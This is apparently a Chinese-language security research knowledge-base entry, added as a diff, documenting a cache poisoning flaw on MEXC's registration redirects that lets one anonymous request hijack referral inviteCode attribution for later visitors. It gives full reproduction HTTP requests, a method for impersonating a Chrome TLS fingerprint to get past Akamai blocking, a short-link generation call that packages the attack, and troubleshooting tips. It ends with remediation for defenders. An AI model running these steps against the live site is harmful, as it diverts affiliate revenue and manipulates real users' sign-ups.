@@ -1,0 +1,176 @@
+# MEXC www.mexc.com /{locale}/register 重定向缓存投毒 → inviteCode 归因劫持
+
+## 结论
+
+Akamai 边缘对 `/{locale}/register`（实测 `/tr-TR/register`）的 301 **按路径缓存，query 不进缓存键**。
+匿名者先 GET 一次 `/tr-TR/register?inviteCode=<V>`，边缘把
+`301 → https://www.mexc.com/tr-CT/register?inviteCode=<V>` 以「路径」为键缓存；
+此后任意**全新无 Cookie 访客**请求 `/tr-TR/register`（不带 query、或自带别的 inviteCode）
+都会拿到同一条 301，被固定重定向到 `<V>` 的注册页。
+
+注册页前端**真实消费**该值：写入 cookie `mexc_invite_code=<V>` 并发起
+`/api/agent/main/invite/invite_code/show_invite_module?inviteCode=<V>` 归因请求。
+因此危害不是「跳转被改」而是**全体访客的返佣归因被单发固定**，无需受害者任何交互。
+
+同键缺陷在 `/vi-VN` 等语言根路径同样成立（308 → `/vi-VN/?inviteCode=<V>`，首页写 cookie）。
+官方短链 `s.mexc.com` 可匿名铸造，能把这整条链打包成品牌短链分发，端到端仍落 `<V>`。
+
+> 与 kb#30805（`mexc-www-akamai-locale-root-redirect-cache-key-query-poisoni`）关系：
+> 同一缓存键缺陷、同一目标。本条是 **`/register` 路径 + 前端真实写入归因 cookie** 的独立复验与升级
+> （kb#30805 停在「落地 URL 的 query 被固定」的 medium 口径，本条证明 query 被业务侧消费，判 high），
+> 并补齐官方短链端到端与 `/vi-VN` 首页写 cookie 的采样时序。排查同类目标时两条可并用。
+
+## 前置条件
+
+1. 零账号、零 Cookie、零 token，匿名。
+2. **Chrome TLS 指纹**：Akamai 对裸 curl / python-requests 回 403。
+   - HTTP 侧：`curl_cffi` `impersonate="chrome131"`。
+   - 浏览器侧：Playwright chromium-1255，`--no-sandbox`；若经 MITM 记录代理必须 `ignore_https_errors=True`
+     （否则卡在证书 → 假阴性）。
+3. 验证者与受害者需命中同一 Akamai POP（缓存是边缘级、TTL 短）；有系统代理时先确认出口 POP。
+4. 只能用自己可控的 canary inviteCode；全程串行，禁止批量投毒生产流量。
+
+## A. 投毒一发
+
+```http
+GET /tr-TR/register?inviteCode=ARTV12601CC3GUUR HTTP/1.1
+Host: www.mexc.com
+User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36
+Accept-Language: en-US
+```
+
+```http
+HTTP/1.1 301
+Location: https://www.mexc.com/tr-CT/register?inviteCode=ARTV12601CC3GUUR
+```
+
+## B. 受害者复现（全新 context，无 Cookie，不带 query）
+
+```http
+GET /tr-TR/register HTTP/1.1
+Host: www.mexc.com
+User-Agent: <Chrome/131>
+Accept-Language: de-DE
+```
+
+浏览器跳转链：
+
+```
+/tr-TR/register
+  →301 https://www.mexc.com/tr-CT/register?inviteCode=ARTV12601CC3GUUR
+  →301 https://www.mexc.com/register?inviteCode=ARTV12601CC3GUUR
+  →200 register page
+```
+
+Location 里的 code 来自缓存条目，不是本次请求带的。
+
+## C. 前端真实消费（本条的核心判据）
+
+落地后在页面上下文执行 / 抓包：
+
+```
+document.cookie
+  → mexc_invite_code=ARTV12601CC3GUUR
+
+Network:
+  XHR https://www.mexc.com/api/agent/main/invite/invite_code/show_invite_module?inviteCode=ARTV12601CC3GUUR
+```
+
+完整链路还会出现：
+
+```
+  GET /ucenter/api/invite_code_info?inviteCode=<V>
+  POST/GET .../compliance_check
+  affiliates.mexc.com/.../<V>/viewings
+```
+
+独立 canary `ARTV12601CIYHPUX` 复验同样命中：`final=/register?inviteCode=ARTV12601CIYHPUX`，cookie 同值。
+
+## D. 语言根路径扩面（同一缓存键）
+
+```
+投毒: GET /vi-VN?inviteCode=ARTV12601VHOME        → 308
+受害: GET /vi-VN（无 query）                       → 308 /vi-VN/?inviteCode=ARTV12601VHOME
+cookie: mexc_invite_code=ARTV12601VHOME
+```
+
+注意时序：8s 采样 cookie 为空，**22s 时才有值**；首页只写 cookie、不发归因 XHR。
+「首页不消费」是采样过早造成的假阴性。
+
+## E. 官方短链端到端
+
+```http
+POST /api/operation/agent/short_url/generate HTTP/1.1
+Host: www.mexc.com
+content-type: application/json
+
+{"useType":"MEVENT","domain":"mexc.com/tr-TR/register?inviteCode=ARTVSHORT1","path":"/download","lang":"en-US"}
+```
+
+```json
+HTTP/1.1 200
+{"data":{"shortUrl":"https://s.mexc.com/mevent/YeGzoXFv"},"code":0,"msg":"success"}
+```
+
+全新浏览器打开 `https://s.mexc.com/mevent/YeGzoXFv`：
+
+```
+s.mexc.com
+  →301 mexc.com/tr-TR/register?inviteCode=ARTVSHORT1/en-US/download
+  →301 www.mexc.com/tr-TR/register?inviteCode=ARTVSHORT1...
+  →301 /tr-CT/register?inviteCode=ARTV12601CC3GUUR     <- 投毒值覆盖短链自带 code
+  →301 /register?inviteCode=ARTV12601CC3GUUR
+  →200
+cookie: mexc_invite_code=ARTV12601CC3GUUR
+XHR   : show_invite_module?inviteCode=ARTV12601CC3GUUR
+```
+
+## F. 阴性对照（必做）
+
+```http
+GET /zz9xq12601/register?inviteCode=ARTV12601CZZ1 HTTP/1.1
+Host: www.mexc.com
+```
+
+```
+HTTP/1.1 301
+Location: https://www.mexc.com/404
+x-cache: NotCacheable from child
+```
+
+无 cookie、无 invite 请求 → 未缓存路径不受影响，排除「所有路径都这样」。
+
+## 生产流量同键旁证
+
+全新浏览器 `GET /en-US/register`（无 query）被 301 到
+`/register?inviteCode=mexc-Mthatg2&utm_source=...&utm_medium=tg_paid&utm_campaign=tier2&pub=55499&record=...`，
+cookie `mexc_invite_code=mexc-Mthatg2`，并真实发出 `/ucenter/api/invite_code_info`、`show_invite_module`、
+`affiliates.mexc.com/.../mexc-Mthatg2/viewings`。
+说明该缓存键在生产中已经被他人写入并回放（本条只是用可控 canary 复现同一机制）。
+
+## 成立判据
+
+三件全中：
+
+1. 投毒发（带 `?inviteCode=<V>`）得到 301/308，Location 回显 `<V>`；
+2. 全新无 Cookie context 请求**不带 query** 的同一路径，Location 仍是 `<V>`；
+3. 落地后 `document.cookie` 出现 `mexc_invite_code=<V>`，且发出 `show_invite_module?inviteCode=<V>`。
+
+只满足 1+2 = 普通重定向异常（medium 口径）；加上 3 才是业务侧真实归因劫持（high）。
+
+## 失败时的常见原因
+
+| 现象 | 原因 |
+|---|---|
+| 403 / 网页被 Akamai 拦 | 裸 curl/requests，缺 Chrome TLS 指纹 → 用 curl_cffi chrome131 |
+| 投毒首发就是 HIT，Location 不是自己的 V | 该路径条目未过期，换 locale / 换 register 前缀或等 TTL |
+| 换机器/换出口后受害者拿不到 V | 不同 Akamai POP，缓存独立 |
+| Location 是 V 但 cookie 为空 | 8s 采样过早（首页需 15–25s）；或只是 301 未真正落地到 register 页 |
+| 浏览器卡住/证书错误 | 经 MITM 代理未设 ignore_https_errors=True |
+| 把结果当误报 | 没做阴性对照（未缓存路径应 301 /404 且无 cookie） |
+
+## 处置建议（给防守方）
+
+- 让 `/`、`/{locale}`、`/{locale}/register` 这类会 30x 到带 query 的路径的 301/308 显式 `Cache-Control: no-store`，
+  或把 query 纳入缓存键；
+- 注册页把 URL 上的 `inviteCode` 写入 cookie 时，加「首触归因」保护（已存在有效归因 cookie 时不覆盖）。
